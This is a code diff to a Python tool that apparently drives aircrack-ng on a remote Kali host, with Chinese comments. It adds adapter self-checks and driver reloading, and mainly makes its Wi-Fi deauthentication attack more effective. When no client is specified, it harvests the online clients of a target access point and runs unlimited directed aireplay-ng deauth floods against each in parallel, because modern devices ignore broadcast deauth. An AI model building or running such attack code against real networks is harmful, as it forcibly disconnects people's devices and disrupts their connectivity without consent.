@@ -231,7 +231,56 @@ class Api:
                               message=f"验证监听模式异常：{e}", progress="验证失败")
                     return
 
-                set_state("scan", progress=f"{mode_name}：网卡 {mon} 已确认监听模式，开始扫描...")
+                # 步骤1.6：网卡活性自检（关键坑：RT5572 切频段后半死，type monitor 正常但收不到帧）
+                #   跑 4 秒 airodump 被动扫，0 AP 就判定网卡假死，自动重载驱动 + 重新开监听。
+                set_state("scan", progress=f"{mode_name}：自检网卡活性（4 秒）...")
+                try:
+                    core.execute_remote("pkill -9 -f airodump-ng 2>/dev/null; sleep 1", True, timeout=10)
+                    core.execute_remote(f"rm -f {core.WORK_DIR}/_probe-*.csv", True, timeout=10)
+                    core.execute_remote(f"iw dev {mon} set channel 1 2>&1", True, timeout=10)
+                    core.execute_remote(
+                        f"cd {core.WORK_DIR} && timeout -s INT 4 airodump-ng -w _probe --output-format csv {mon} > /dev/null 2>&1",
+                        True, timeout=12)
+                    __import__('time').sleep(1)
+                    _, probe_csv, _ = core.execute_remote(
+                        f"cat {core.WORK_DIR}/_probe-01.csv 2>/dev/null | grep -cE '^[0-9A-Fa-f:]{{17}},' || echo 0",
+                        timeout=8)
+                    probe_count = 0
+                    m = re.search(r'\d+', probe_csv or '')
+                    if m:
+                        probe_count = int(m.group(0))
+                    self.push_log(f"[扫描] 网卡活性自检: 4s 捕获 {probe_count} 个 AP")
+                    if probe_count == 0:
+                        self.push_log("[扫描] 网卡假死，自动重载驱动并重新开启监听...")
+                        set_state("scan", progress=f"{mode_name}：网卡假死，重载驱动...")
+                        # 自动检测驱动名，rmmod+modprobe
+                        _, drv, _ = core.execute_remote(
+                            f"readlink /sys/class/net/{mon}/device/driver 2>/dev/null | xargs basename 2>/dev/null",
+                            timeout=8)
+                        drv = (drv or "").strip()
+                        if drv:
+                            core.execute_remote(
+                                f"rmmod {drv} 2>/dev/null; modprobe {drv} 2>&1", True, timeout=30)
+                        else:
+                            core.execute_remote(
+                                "for m in rt2800usb 8812au 8821au mt7601u ath9k_htc brcmfmac; do "
+                                "rmmod $m 2>/dev/null; modprobe $m 2>/dev/null; done",
+                                True, timeout=30)
+                        __import__('time').sleep(5)
+                        # 重新开监听
+                        core.execute_remote("airmon-ng check kill 2>/dev/null; systemctl stop NetworkManager wpa_supplicant 2>/dev/null", True, timeout=15)
+                        core.monitor_interface = None
+                        if not core.ensure_adapter_and_monitor():
+                            set_state("scan", running=False, done=True, ok=False,
+                                      message="网卡假死重载后无法重新开启监听。请在 Kali 手动执行: sudo airmon-ng check kill && sudo airmon-ng start wlan0",
+                                      progress="重载后开监听失败")
+                            return
+                        mon = core.monitor_interface or mon
+                        self.push_log(f"[扫描] 驱动重载完成，新监听网卡: {mon}")
+                except Exception as e:
+                    self.push_log(f"[扫描] 网卡活性自检异常（继续尝试扫描）: {e}")
+
+                set_state("scan", progress=f"{mode_name}：网卡 {mon} 已就绪，开始扫描...")
 
                 # 步骤2：扫描（被动=airodump-ng，主动=iw dev scan）
                 import time as _time
@@ -257,8 +306,22 @@ class Api:
                     core.monitor_interface = None
                     core.execute_remote("systemctl stop NetworkManager wpa_supplicant 2>/dev/null", True, timeout=10)
                     # 2) 重载无线驱动模块，让 managed 接口干净可用
-                    self.push_log(f"[扫描] 重载无线驱动 (rt2800usb) ...")
-                    core.execute_remote("rmmod rt2800usb 2>/dev/null; rmmod rt2800lib rt2x00usb rt2x00lib 2>/dev/null; modprobe rt2800usb 2>&1", True, timeout=30)
+                    #    自动检测驱动名，不硬编码（兼容 RT5572/rt2800usb、RTL8812AU/8812au 等）
+                    _, drv, _ = core.execute_remote(
+                        f"readlink /sys/class/net/{mon}/device/driver 2>/dev/null | xargs basename 2>/dev/null",
+                        timeout=8)
+                    drv = (drv or "").strip()
+                    self.push_log(f"[扫描] 网卡驱动: {drv or '(未知)'}")
+                    if drv:
+                        core.execute_remote(
+                            f"rmmod {drv} 2>/dev/null; modprobe {drv} 2>&1",
+                            True, timeout=30)
+                    else:
+                        # 兜底：常见驱动都试一遍
+                        core.execute_remote(
+                            "for m in rt2800usb 8812au 8821au mt7601u ath9k_htc brcmfmac; do "
+                            "rmmod $m 2>/dev/null; modprobe $m 2>/dev/null; done",
+                            True, timeout=30)
                     __import__('time').sleep(4)
                     # 3) 回读 wlan0 是否出现
                     _, wlan_check, _ = core.execute_remote(f"iw dev {phy_if} info 2>&1 | head -1; ip -br link show {phy_if} 2>&1", timeout=8)
@@ -483,13 +546,102 @@ class Api:
 
                 set_state("deauth", progress=f"信道 {channel} 已锁定，启动 aireplay-ng 持续 deauth...")
 
+                # ===== 步骤 1.5：网卡活性自检（关键坑：RT5572 切频段后半死，aireplay 收不到 beacon 白等）=====
+                #   跑 4 秒 airodump 被动扫该信道，0 AP 就判定网卡假死，自动重载驱动 + 重开监听。
+                try:
+                    core.execute_remote("pkill -9 -f airodump-ng 2>/dev/null; sleep 1", True, timeout=10)
+                    core.execute_remote(f"rm -f {core.WORK_DIR}/_deprobe-*.csv", True, timeout=10)
+                    core.execute_remote(f"iw dev {mon} set channel {channel} 2>&1", True, timeout=10)
+                    core.execute_remote(
+                        f"cd {core.WORK_DIR} && timeout -s INT 4 airodump-ng -c {channel} -w _deprobe --output-format csv {mon} > /dev/null 2>&1",
+                        True, timeout=12)
+                    __import__('time').sleep(1)
+                    _, probe_csv, _ = core.execute_remote(
+                        f"cat {core.WORK_DIR}/_deprobe-01.csv 2>/dev/null | grep -cE '^[0-9A-Fa-f:]{{17}},' || echo 0",
+                        timeout=8)
+                    probe_count = 0
+                    m = re.search(r'\d+', probe_csv or '')
+                    if m:
+                        probe_count = int(m.group(0))
+                    self.push_log(f"[deauth] 网卡活性自检: 4s 捕获 {probe_count} 个 AP")
+                    if probe_count == 0:
+                        self.push_log("[deauth] 网卡假死，自动重载驱动并重新开启监听...")
+                        set_state("deauth", progress=f"网卡假死，重载驱动...")
+                        _, drv, _ = core.execute_remote(
+                            f"readlink /sys/class/net/{mon}/device/driver 2>/dev/null | xargs basename 2>/dev/null",
+                            timeout=8)
+                        drv = (drv or "").strip()
+                        if drv:
+                            core.execute_remote(
+                                f"rmmod {drv} 2>/dev/null; modprobe {drv} 2>&1", True, timeout=30)
+                        else:
+                            core.execute_remote(
+                                "for m in rt2800usb 8812au 8821au mt7601u ath9k_htc brcmfmac; do "
+                                "rmmod $m 2>/dev/null; modprobe $m 2>/dev/null; done",
+                                True, timeout=30)
+                        __import__('time').sleep(5)
+                        core.execute_remote("airmon-ng check kill 2>/dev/null; systemctl stop NetworkManager wpa_supplicant 2>/dev/null", True, timeout=15)
+                        core.monitor_interface = None
+                        if not core.ensure_adapter_and_monitor():
+                            set_state("deauth", running=False, done=True, ok=False,
+                                      message="网卡假死重载后无法重新开启监听。请在 Kali 手动执行: sudo airmon-ng check kill && sudo airmon-ng start wlan0",
+                                      progress="重载后开监听失败")
+                            return
+                        mon = core.monitor_interface or mon
+                        # 重锁信道
+                        core.lock_channel(channel, verify=True, retries=3)
+                        self.push_log(f"[deauth] 驱动重载完成，新监听网卡: {mon}")
+                except Exception as e:
+                    self.push_log(f"[deauth] 网卡活性自检异常（继续尝试发包）: {e}")
+
                 # 构造 aireplay-ng 命令
                 # --deauth 0 = 无限发（踢设备的关键，之前发1个帧根本踢不下去）
-                cmd_parts = ["aireplay-ng", "--deauth", "0", "-a", bssid]
-                if client_mac:
-                    cmd_parts.extend(["-c", client_mac])
-                cmd_parts.append(mon)
-                aireplay_cmd = " ".join(cmd_parts)
+                # 关键：现代手机/笔记本默认过滤"广播 deauth"，必须定向到具体客户端才踢得掉。
+                #   所以 client_mac 留空时，先抓 8 秒该 AP 的在线客户端列表，对每个定向发；
+                #   抓不到客户端才退回广播（老设备/无 PMF 的环境广播也能踢）。
+                if not client_mac:
+                    set_state("deauth", progress="deauth：抓在线客户端（8s）...")
+                    # 自己抓客户端，不依赖 core.selected_network（GUI 里可能没设）
+                    _, cli_csv, _ = core.execute_remote(
+                        f"airodump-ng -c {channel} --bssid {bssid} "
+                        f"--output-format csv -w {core.WORK_DIR}/decli "
+                        f"--write-interval 1 {mon} & "
+                        f"PID=$!; sleep 8; kill $PID 2>/dev/null; wait $PID 2>/dev/null; "
+                        f"cat {core.WORK_DIR}/decli-01.csv 2>/dev/null; "
+                        f"rm -f {core.WORK_DIR}/decli-*",
+                        True, timeout=25)
+                    online_clients = []
+                    in_station = False
+                    for raw in (cli_csv or "").splitlines():
+                        line = raw.strip()
+                        if line.startswith("Station MAC"):
+                            in_station = True; continue
+                        if not in_station or not line:
+                            continue
+                        parts = [p.strip() for p in line.split(",")]
+                        if len(parts) >= 6 and parts[5].upper() == bssid.upper():
+                            online_clients.append(parts[0])
+                    self.push_log(f"[deauth] 在线客户端: {online_clients or '(无)'}")
+                    targets = online_clients if online_clients else []
+                else:
+                    targets = [client_mac]
+
+                if targets:
+                    # 定向 deauth：--deauth 0 无限发，不重启 aireplay-ng（重启会重新等 beacon）
+                    target_list = " ".join(targets)
+                    self.push_log(f"[deauth] 定向目标: {target_list}")
+                    if len(targets) == 1:
+                        # 单客户端：直接无限定向发
+                        aireplay_cmd = f"aireplay-ng --deauth 0 -a {bssid} -c {targets[0]} {mon}"
+                    else:
+                        # 多客户端：并行多个 aireplay-ng 实例，各定向一个
+                        cmds = [f"aireplay-ng --deauth 0 -a {bssid} -c {c} {mon}" for c in targets]
+                        aireplay_cmd = " & ".join(cmds) + " &"
+                else:
+                    # 没抓到客户端帧（手机静默省电时常见），仍发广播 deauth 给 AP
+                    # aireplay-ng 对 AP 发 deauth 会踢掉所有关联客户端
+                    self.push_log(f"[deauth] 未抓到客户端帧，发广播 deauth（对 AP）")
+                    aireplay_cmd = f"aireplay-ng --deauth 0 -a {bssid} {mon}"
 
                 # 先清掉残留
                 core.execute_remote("pkill -9 -f aireplay-ng 2>/dev/null; sleep 1", True, timeout=10)
@@ -535,8 +687,8 @@ class Api:
                     _, full_log, _ = core.execute_remote(f"cat {log_file} 2>&1", timeout=5)
                     full_log = (full_log or "").strip()
 
-                    # 日志出现 Sending DeAuth 才说明真的在发包
-                    if re.search(r"Sending DeAuth", full_log, re.IGNORECASE):
+                    # 日志出现 Sending ... DeAuth 才说明真的在发包（aireplay-ng 实际输出 "Sending 64 directed DeAuth"）
+                    if re.search(r"Sending.*DeAuth", full_log, re.IGNORECASE):
                         first_frame_ok = True
                         break
 
@@ -576,7 +728,7 @@ class Api:
                     elapsed = int(__import__('time').time() - start_time)
                     # 每 3 秒读一次日志，统计真实发送帧数
                     _, log_full, _ = core.execute_remote(f"cat {log_file} 2>/dev/null", timeout=5)
-                    sent = len(re.findall(r"Sending DeAuth", log_full or "", re.IGNORECASE))
+                    sent = len(re.findall(r"Sending.*DeAuth", log_full or "", re.IGNORECASE))
                     set_state("deauth",
                               progress=f"已持续 {elapsed}s ｜ 已发送 {sent} 个反认证帧",
                               log=(log_full or "")[-600:])
@@ -585,7 +737,7 @@ class Api:
                 # 停止：kill aireplay-ng
                 core.execute_remote(f"kill {pid} 2>/dev/null; pkill -9 -f aireplay-ng 2>/dev/null", True, timeout=10)
                 _, log_final, _ = core.execute_remote(f"cat {log_file} 2>/dev/null", timeout=5)
-                sent_total = len(re.findall(r"Sending DeAuth", log_final or "", re.IGNORECASE))
+                sent_total = len(re.findall(r"Sending.*DeAuth", log_final or "", re.IGNORECASE))
                 stopped = stop_flags.get("deauth", False)
                 elapsed = int(__import__('time').time() - start_time)
                 if stopped:
